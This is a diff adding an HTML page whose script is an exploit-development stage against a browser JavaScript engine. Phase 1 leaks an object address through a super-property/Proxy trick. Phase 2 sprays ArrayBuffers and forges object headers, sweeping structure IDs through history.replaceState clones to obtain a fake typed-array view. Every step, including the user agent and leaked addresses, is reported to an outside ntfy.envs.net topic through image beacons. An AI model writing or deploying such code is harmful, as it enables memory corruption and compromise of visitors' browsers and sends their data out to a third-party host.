@@ -1,0 +1,190 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>wA</title>
+<style>
+  html,body{margin:0;background:#000;color:#c0ffc0;font:12px/1.45 monospace;padding:8px}
+  #big{font:15px/1.4 monospace;font-weight:700;white-space:pre-wrap;word-break:break-all}
+  #log{color:#9a85b8;font-size:10px;white-space:pre-wrap;margin-top:8px}
+</style>
+</head>
+<body>
+<div id="big">wA starting…</div>
+<div id="log"></div>
+<script>
+window.addEventListener("error", function (e) {
+  try {
+    var t = "WAERR " + (e.message || "?") + " @" + (e.lineno || 0);
+    var i = new Image();
+    i.src = "https://ntfy.envs.net/rmiharg-949beb0e10cc4fa0b3/publish?message=" + encodeURIComponent(t);
+  } catch (x) {}
+});
+// w9 showed the clone throws when slot 2 points at a forged header
+// ("Unable to deserialize data") while wob2 cloned fine when slot 2 pointed at a
+// real object. So the deserializer validates the cell.
+//
+// Consequences, tested here in order:
+//   1. control: point at a real object -> the clone must succeed (proves the
+//      graph and sizes are fine and the throw is about the header)
+//   2. sweep structureIDs by attempting a clone per candidate and treating the
+//      throw as "invalid", stopping at the first one that deserializes
+(function () {
+  "use strict";
+  var big = document.getElementById("big");
+  var logEl = document.getElementById("log");
+  var TOPIC = "rmiharg-949beb0e10cc4fa0b3";
+  var seq = 0;
+  function send(line) {
+    seq++;
+    var t = "WA " + seq + " " + line;
+    try { var img = new Image(); img.src = "https://ntfy.envs.net/" + TOPIC + "/publish?message=" + encodeURIComponent(t); } catch (e) {}
+    try { console.log("[WA] " + t); } catch (e) {}
+    logEl.textContent += t + "\n";
+  }
+  function show(t) { big.textContent = t; }
+
+  var f64 = new Float64Array(1), u32 = new Uint32Array(f64.buffer);
+  function hx(a) { return (a.hi >>> 0).toString(16).padStart(8, "0") + (a.lo >>> 0).toString(16).padStart(8, "0"); }
+  var hdr = new Float64Array(1), hb = new Uint8Array(hdr.buffer);
+  function header(sid, indexing, type, flags, state) {
+    hb[0] = sid & 0xff; hb[1] = (sid >>> 8) & 0xff; hb[2] = 0; hb[3] = 0;
+    hb[4] = indexing & 0xff; hb[5] = type & 0xff; hb[6] = flags & 0xff; hb[7] = state & 0xff;
+    return hdr[0];
+  }
+
+  var BUF = 0x400000, CLEN = 0x10000;
+  var fakeHost = { q0: header(0x80, 0, 0x2c, 6, 1), q1: 1.1, q2: 1.1, q3: { keep: 0x4141 } };
+
+  send("START ua=" + navigator.userAgent.slice(0, 55) + " buf=0x" + BUF.toString(16));
+  show("wA phase 1: addrof…");
+
+  var hostAddr = null;
+  (function phase1() {
+    var s = null, sym = null, scope = null, getter = null;
+    try {
+      class Leaker { leak() { return super.foo; } }
+      Leaker.prototype.__proto__ = new Proxy({}, { get: function (t, p, r) { return r; } });
+      var leakFn = Leaker.prototype.leak;
+      scope = (function () { return leakFn(); })();
+      getter = function () {};
+      for (var i = 0; i < 0x2000; i++) getter[i] = i;
+      getter[0] = fakeHost;
+      Object.defineProperty(scope, "a", { get: getter, configurable: true });
+      sym = Object(scope.a);
+      s = sym.toString();
+      send("LEAK len=" + s.length);
+      var view = new DataView(new ArrayBuffer(8));
+      for (var q = 0; q < 4; q++) {
+        var c = s.charCodeAt(7 + q);
+        view.setUint8(q * 2, c & 0xff);
+        view.setUint8(q * 2 + 1, c >> 8);
+      }
+      hostAddr = { lo: view.getUint32(0, true), hi: view.getUint32(4, true) };
+    } catch (e) {
+      send("ADDROF threw=" + e.name);
+      show("wA\naddrof threw");
+      return;
+    } finally { s = null; sym = null; scope = null; getter = null; }
+    send("HOST 0x" + hx(hostAddr));
+    setTimeout(function () {
+      try { var junk = new Array(20000); for (var j = 0; j < 20000; j++) junk[j] = {}; junk = null; } catch (e) {}
+      setTimeout(phase2, 500);
+    }, 400);
+  })();
+
+  // ---- phase 2 ----------------------------------------------------------
+  function phase2() {
+    var base = { lo: (hostAddr.lo + 0x10) >>> 0, hi: hostAddr.hi + ((hostAddr.lo + 0x10) < hostAddr.lo ? 1 : 0) };
+
+    var crafted = new Array(CLEN);
+    var spray = new Array(CLEN - 3);
+    var i = 0;
+    spray[i++] = BigInt(1);
+    spray[i++] = new ArrayBuffer(BUF);
+    spray[i++] = new ArrayBuffer(BUF);
+    for (; i < spray.length; i++) spray[i] = {};
+    crafted[0] = spray;
+    crafted[1] = {};
+    crafted[2] = crafted;
+    crafted[CLEN - 6] = -64000;
+
+    var s1 = new Uint32Array(spray[1]);
+    var s2 = new Uint32Array(spray[2]);
+
+    function fill(addr) {
+      for (var w = 0; w < s1.length; w += 2) { s1[w] = addr.lo; s1[w + 1] = addr.hi; }
+      s2.set(s1);
+    }
+
+    function tryClone(addr) {
+      fill(addr);
+      try {
+        history.replaceState(crafted, "");
+        var st = history.state;
+        history.replaceState(null, "");
+        return { ok: true, st: st };
+      } catch (e) {
+        return { ok: false, err: String(e.message).slice(0, 40) };
+      }
+    }
+
+    // 1. control: a real object must clone (this is wob2's proven case)
+    var ctrl = tryClone({ lo: hostAddr.lo, hi: hostAddr.hi });
+    send("CONTROL ok=" + ctrl.ok + (ctrl.ok ? " len=0x" + (ctrl.st.length >>> 0).toString(16) : " err=" + ctrl.err));
+    if (!ctrl.ok) {
+      show("wA\ncontrol clone failed -- not the header");
+      send("VERDICT control-failed");
+      send("DONE");
+      return;
+    }
+    try { history.replaceState(null, ""); } catch (e) {}
+
+    // 2. sweep structureIDs; a throw means that header is not a real structure
+    show("wA sweeping structureIDs by clone…");
+    var types = [0x2c, 0x2b, 0x2d, 0x2a, 0x29, 0x28];
+    var found = null, tries = 0, lastErr = "";
+    for (var ti = 0; ti < types.length && !found; ti++) {
+      for (var sid = 0x20; sid <= 0x3ff; sid++) {
+        fakeHost.q0 = header(sid, 0, types[ti], 6, 1);
+        var r = tryClone(base);
+        tries++;
+        if (r.ok) {
+          var tip = r.st && typeof r.st[2] === "object" ? r.st[2] : null;
+          var len = null, bpe = null;
+          if (tip && tip !== r.st) {
+            try { len = tip.length; } catch (e) {}
+            try { bpe = tip.BYTES_PER_ELEMENT; } catch (e) {}
+          }
+          if (len !== null) {
+            found = { sid: sid, type: types[ti], len: len, bpe: bpe, tries: tries };
+            break;
+          }
+          // valid structure but not a view: note it once
+          if (!found && tries < 200) send("NONVIEW sid=0x" + sid.toString(16) + " len=" + len + " bpe=" + bpe);
+        } else {
+          lastErr = r.err;
+        }
+        if ((tries % 40) === 0) show("wA sweep… sid=0x" + sid.toString(16) + " t=0x" + types[ti].toString(16) + " tries=" + tries);
+        try { crafted = crafted; } catch (e) {}
+      }
+    }
+
+    if (!found) {
+      show("wA\nno view header found (tries=" + tries + ")");
+      send("VERDICT no-view tries=" + tries + " lastErr=" + lastErr);
+      send("DONE");
+      return;
+    }
+
+    send("FOUND sid=0x" + found.sid.toString(16) + " type=0x" + found.type.toString(16) +
+      " len=" + found.len + " bpe=" + found.bpe + " tries=" + found.tries);
+    show("wA FOUND sid=0x" + found.sid.toString(16) + "\nbpe=" + found.bpe);
+    send("VERDICT view-found");
+    send("DONE");
+  }
+})();
+</script>
+</body>
+</html>
